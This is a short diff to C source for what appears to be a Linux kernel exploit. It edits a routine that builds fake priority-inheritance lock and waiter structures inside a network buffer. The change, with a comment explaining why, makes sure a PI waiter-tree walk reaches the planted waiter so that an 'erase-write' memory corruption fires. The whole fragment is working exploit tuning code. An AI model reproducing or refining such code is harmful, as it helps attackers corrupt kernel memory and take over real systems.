@@ -643,15 +643,12 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     unsigned char *p = skb_buf + chunk + SKB_FRAG_BIAS;
 
     put32(p, LOCK_OFF + 0x00, 0);
-    if (payload_mode == PAGE_PAYLOAD_SLIDE) {
-      put64(p, LOCK_OFF + 0x08, 0);
-      put64(p, LOCK_OFF + 0x10, 0);
-      put64(p, LOCK_OFF + 0x18, 0);
-    } else {
-      put64(p, LOCK_OFF + 0x08, fake_w0);
-      put64(p, LOCK_OFF + 0x10, fake_w0);
-      put64(p, LOCK_OFF + 0x18, fake_task | 1);
-    }
+    /* slide mode now ALSO populates the fake lock's waiters tree: the PI
+     * walk must find W0 there for the erase-write to fire (empty tree in
+     * slide mode left the walk with nothing to erase -> no write) */
+    put64(p, LOCK_OFF + 0x08, fake_w0);
+    put64(p, LOCK_OFF + 0x10, fake_w0);
+    put64(p, LOCK_OFF + 0x18, fake_task | 1);
 
     put64(p, W0_OFF + 0x00, 1);
     put64(p, W0_OFF + 0x08, 0);
